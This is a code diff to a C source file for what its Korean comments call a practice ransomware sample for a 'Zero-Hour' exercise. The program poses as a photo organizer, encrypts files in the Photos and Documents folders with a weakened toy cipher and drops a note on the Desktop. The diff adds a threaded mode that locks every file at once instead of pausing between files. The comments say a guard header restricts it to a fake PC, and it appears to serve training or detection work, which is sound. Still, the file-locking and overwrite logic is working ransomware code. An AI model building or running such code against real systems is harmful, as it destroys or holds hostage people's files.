@@ -1,6 +1,6 @@
 // 견본 1: 사진 정리 프로그램인 척하면서 사진을 잠근다. 랜섬웨어의 뼈대만 흉내 낸 연습용이다.
 // 가짜 PC 밖에서는 움직이지 않고(guard.h), 암호는 일부러 라운드를 줄인 장난감이다. 퍼지거나 숨는 기능은 없다.
-//   -DCIPHER=0..5  섞는 방법   -DKEY=0 난수 · 1 시계 · 2 박힌 값
+//   -DCIPHER=0..5  섞는 방법   -DKEY=0 난수 · 1 시계 · 2 박힌 값   -DTHREADS 파일마다 스레드를 하나씩 띄워 한꺼번에
 #include "guard.h"
 #include <wincrypt.h>
 #ifndef CIPHER
@@ -18,7 +18,9 @@ u8 g_key[32] = {0x5a, 0x65, 0x72, 0x6f, 0x91, 0x3c, 0x48, 0x6f, 0x75, 0x72, 0x17
 #else
 u8 g_key[32];
 #endif
+#ifndef THREADS
 static u8 g_buf[4096];
+#endif
 
 #define ROL(x, n) ((x) << (n) | (x) >> (32 - (n)))
 
@@ -80,6 +82,9 @@ __attribute__((noinline)) void lock_file(const WCHAR *path) {
   HANDLE h = CreateFileW(path, GENERIC_READ | GENERIC_WRITE, 0, 0, OPEN_EXISTING, 0, 0);
   if (h == INVALID_HANDLE_VALUE) return;
   DWORD n, w;
+#ifdef THREADS
+  u8 g_buf[4096];
+#endif
   for (u32 at = 0; ReadFile(h, g_buf, sizeof g_buf, &n, 0) && n; at += n) {
     mix_bytes(g_buf, n, at);
     SetFilePointer(h, at, 0, FILE_BEGIN);
@@ -92,6 +97,17 @@ __attribute__((noinline)) void lock_file(const WCHAR *path) {
   MoveFileW(path, to);
 }
 
+#ifdef THREADS
+static HANDLE g_jobs[64];
+static int g_count;
+static DWORD WINAPI job(void *path) { lock_file(path); return 0; }
+static void lock_soon(const WCHAR *path) {
+  WCHAR *p = HeapAlloc(GetProcessHeap(), 0, 2 * MAX_PATH);
+  lstrcpyW(p, path);
+  if (g_count < 64) g_jobs[g_count++] = CreateThread(0, 0, job, p, 0, 0);
+}
+#endif
+
 __attribute__((noinline)) void lock_folder(const WCHAR *dir) {
   WCHAR path[MAX_PATH];
   WIN32_FIND_DATAW f;
@@ -103,8 +119,12 @@ __attribute__((noinline)) void lock_folder(const WCHAR *dir) {
     if (f.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) continue;
     lstrcpyW(path, dir);
     lstrcatW(path, f.cFileName);
+#ifdef THREADS
+    lock_soon(path);
+#else
     lock_file(path);
     Sleep(400);
+#endif
   } while (FindNextFileW(h, &f));
   FindClose(h);
 }
@@ -123,6 +143,9 @@ int WINAPI WinMain(HINSTANCE a, HINSTANCE b, LPSTR c, int d) {
   }
   lock_folder(HOME L"Photos\\");
   lock_folder(HOME L"Documents\\");
+#ifdef THREADS
+  WaitForMultipleObjects(g_count, g_jobs, TRUE, INFINITE);
+#endif
   static const char note[] = "\xef\xbb\xbf당신의 사진과 문서를 잠갔습니다.\r\n(Zero-Hour 연습용 견본입니다. 돈을 요구하지 않습니다.)\r\n";
   HANDLE h = CreateFileW(HOME L"Desktop\\읽어보세요.txt", GENERIC_WRITE, 0, 0, CREATE_ALWAYS, 0, 0);
   DWORD w;
